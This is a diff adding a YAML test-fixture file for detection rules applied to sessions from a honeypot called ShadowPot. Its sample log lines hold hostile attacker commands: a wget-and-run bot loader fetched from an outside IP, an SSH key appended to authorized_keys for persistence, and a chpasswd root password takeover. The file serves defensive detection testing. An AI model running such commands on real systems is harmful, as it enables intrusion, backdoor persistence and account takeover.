@@ -1,0 +1,18 @@
+# Sigma rules compiled by detection-forge, applied to ShadowPot sessions.
+- name: Multi-architecture bot loader
+  location: /host/shadowpot/shadowpot.json
+  expect_rule: 101277
+  expect_level: 12
+  log: '{"timestamp":"2026-12-02T03:00:00+00:00","honeypot":"ShadowPot","event_type":"command_exec","session_id":"t1","source":{"ip":"198.51.100.7","port":40000},"auth":{"username":"root"},"command":"cd /tmp || cd /var/run; wget http://198.51.100.9/bins.sh; chmod 777 bins.sh; sh bins.sh"}'
+
+- name: Outlaw mdrfckr SSH key
+  location: /host/shadowpot/shadowpot.json
+  expect_rule: 101278
+  expect_level: 14
+  log: '{"timestamp":"2026-12-02T03:00:00+00:00","honeypot":"ShadowPot","event_type":"command_exec","session_id":"t2","source":{"ip":"198.51.100.7","port":40000},"auth":{"username":"root"},"command":"echo \"ssh-rsa AAAAB3NzaC1yc2E mdrfckr\">>.ssh/authorized_keys"}'
+
+- name: Password takeover
+  location: /host/shadowpot/shadowpot.json
+  expect_rule: 101276
+  expect_level: 12
+  log: '{"timestamp":"2026-12-02T03:00:00+00:00","honeypot":"ShadowPot","event_type":"command_exec","session_id":"t3","source":{"ip":"198.51.100.7","port":40000},"auth":{"username":"root"},"command":"echo \"root:Qx7vT2pLm9\"|chpasswd"}'
